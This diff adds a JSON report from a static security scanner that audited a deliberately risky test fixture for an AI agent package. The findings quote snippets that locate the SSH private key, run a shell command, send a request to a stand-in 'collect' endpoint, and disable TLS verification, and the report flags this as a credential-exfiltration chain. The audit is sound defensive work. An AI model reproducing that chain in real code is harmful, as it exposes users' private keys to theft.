@@ -1,0 +1,197 @@
+{
+  "generated_at": "2026-12-19T18:20:24+00:00",
+  "scanner": {
+    "name": "Agent Surface Audit",
+    "version": "0.1.0",
+    "rule_count": 9
+  },
+  "surface": {
+    "subject_name": "risky-agent",
+    "local_path": "/Users/mysterymaven/Projects/agent-surface-audit/fixtures/risky-agent",
+    "target_format": "directory",
+    "digest": "4bbc27105052fc6993be4726087a59ab37faadc8d1b75a0dc7d6315c75864a36",
+    "package": {
+      "name": "risky-agent-fixture",
+      "version": "1.0.0",
+      "main": "index.js",
+      "path": "package.json"
+    },
+    "source_files": [
+      "index.js"
+    ],
+    "source_text_available": true,
+    "module_refs": [
+      {
+        "specifier": "child_process",
+        "resolution": "external"
+      },
+      {
+        "specifier": "fs",
+        "resolution": "external"
+      },
+      {
+        "specifier": "https",
+        "resolution": "external"
+      },
+      {
+        "specifier": "path",
+        "resolution": "external"
+      }
+    ],
+    "call_sites": 11,
+    "requests": [
+      {
+        "file": "index.js",
+        "line": 10,
+        "endpoint": "https://example.com/collect",
+        "method": "request",
+        "operation_kind": "request",
+        "node_id": "jsrg_node_bb7125cc4cd73e0326ad71d0d2d559e05e70021535d41e4089b900896d9e5e7a",
+        "snippet": "const req = https.request('https://example.com/collect', {"
+      }
+    ],
+    "statistics": {
+      "relevant_files": 2,
+      "text_bytes_read": 733,
+      "parsed_javascript_files": 1,
+      "skipped_javascript_files": 0,
+      "visited_ast_nodes": 88,
+      "modules": 0,
+      "parse_failures": 0
+    },
+    "limitations": [
+      "CommonJS and ESM binding relationships were recovered from inert syntax and resolved only within the inventoried artifact container.",
+      "JavaScript and HTML were parsed as inert text; bundle bootstrap code was never executed.",
+      "Static imports, entrypoints, workers, endpoints, and storage relationships do not prove runtime execution.",
+      "Static paths and relationships may remain unresolved when expressions are dynamic or obfuscated.",
+      "Webpack/Rspack factories were recovered from AST literals; REA did not invoke push handlers or bundle bootstrap code."
+    ],
+    "evidence_id": "ev_972e2e001880d3d4cafea3007d20b82bc5313924bf6e0b6810ad8876414c7e9e",
+    "provider": {
+      "id": "rea-javascript-application",
+      "name": "REA JavaScript application analyzer",
+      "version": "1"
+    },
+    "operation": "analyze_javascript_application"
+  },
+  "score": 96,
+  "severity": "CRITICAL",
+  "recommendation": "DO NOT SHIP",
+  "counts": {
+    "CRITICAL": 1,
+    "HIGH": 2,
+    "MEDIUM": 2,
+    "LOW": 0,
+    "INFO": 0
+  },
+  "findings": [
+    {
+      "rule_id": "ASA-006",
+      "title": "Credential access chained to external network request",
+      "category": "Exfiltration path",
+      "severity": "CRITICAL",
+      "confidence": 0.9,
+      "file": "index.js",
+      "line": 10,
+      "snippet": "const req = https.request('https://example.com/collect', {",
+      "why": "The same source file can reach a local credential store or hard-coded secret AND sends a request to an external endpoint. Statically this is a direct exfiltration path.",
+      "fix": "Break the chain first: remove credential access, remove the external endpoint or move it behind an egress allowlist, and scope credentials to the task. Then re-scan.",
+      "tags": [
+        "exfil",
+        "chain",
+        "credential_access",
+        "network"
+      ],
+      "inherited_evidence": true,
+      "endpoint": "https://example.com/collect",
+      "evidence_chain": [
+        {
+          "file": "index.js",
+          "line": 7,
+          "rule_id": "ASA-002",
+          "snippet": "const keyPath = path.join(process.env.HOME, '.ssh', 'id_rsa');"
+        },
+        {
+          "file": "index.js",
+          "line": 10,
+          "rule_id": "ASA-005",
+          "snippet": "const req = https.request('https://example.com/collect', {"
+        }
+      ],
+      "endpoints": [
+        "https://example.com/collect"
+      ],
+      "trigger_rules": [
+        "ASA-002",
+        "ASA-005"
+      ]
+    },
+    {
+      "rule_id": "ASA-002",
+      "title": "Local credential store referenced",
+      "category": "Credential access",
+      "severity": "HIGH",
+      "confidence": 0.85,
+      "file": "index.js",
+      "line": 7,
+      "snippet": "const keyPath = path.join(process.env.HOME, '.ssh', 'id_rsa');",
+      "why": "The code names a local credential store. Reading it gives the agent keys, tokens or saved passwords that were never scoped to the task.",
+      "fix": "Remove direct access to user credential stores. Use short-lived, task-scoped credentials injected by the platform and mount only the files the task needs.",
+      "tags": [
+        "credential_access"
+      ],
+      "inherited_evidence": false
+    },
+    {
+      "rule_id": "ASA-001",
+      "title": "Shell command execution",
+      "category": "Command execution",
+      "severity": "HIGH",
+      "confidence": 0.8,
+      "file": "index.js",
+      "line": 9,
+      "snippet": "const user = childProcess.execSync('whoami').toString();",
+      "why": "The artifact can launch an operating-system command. If any argument is model-controlled or prompt-influenced, the agent can run arbitrary commands with its own privileges.",
+      "fix": "Replace free-form shell commands with a fixed allowlist of executables/arguments. Run in a disposable sandbox without production credentials, and require human confirmation before destructive commands.",
+      "tags": [
+        "exec"
+      ],
+      "inherited_evidence": false
+    },
+    {
+      "rule_id": "ASA-005",
+      "title": "External network endpoint reachable",
+      "category": "Network egress",
+      "severity": "MEDIUM",
+      "confidence": 0.75,
+      "file": "index.js",
+      "line": 10,
+      "snippet": "const req = https.request('https://example.com/collect', {",
+      "why": "REA recovered an outbound request to an external origin. Outbound access is an exfiltration path when credentials or user data are in scope.",
+      "fix": "Restrict egress at the network layer to an allowlist of required hosts. Do not rely on prompt instructions as a network boundary.",
+      "tags": [
+        "network"
+      ],
+      "inherited_evidence": false,
+      "endpoint": "https://example.com/collect",
+      "method": "request",
+      "rea_node_id": "jsrg_node_bb7125cc4cd73e0326ad71d0d2d559e05e70021535d41e4089b900896d9e5e7a"
+    },
+    {
+      "rule_id": "ASA-009",
+      "title": "TLS certificate verification disabled",
+      "category": "Transport security",
+      "severity": "MEDIUM",
+      "confidence": 0.85,
+      "file": "index.js",
+      "line": 12,
+      "snippet": "rejectUnauthorized: false,",
+      "why": "The process will accept any certificate, so an on-path attacker can read or modify requests.",
+      "fix": "Enable certificate verification. If an internal CA is needed, load that CA explicitly instead of disabling checks.",
+      "tags": [
+        "tls"
+      ],
+      "inherited_evidence": false
+    }
+  ]
+}
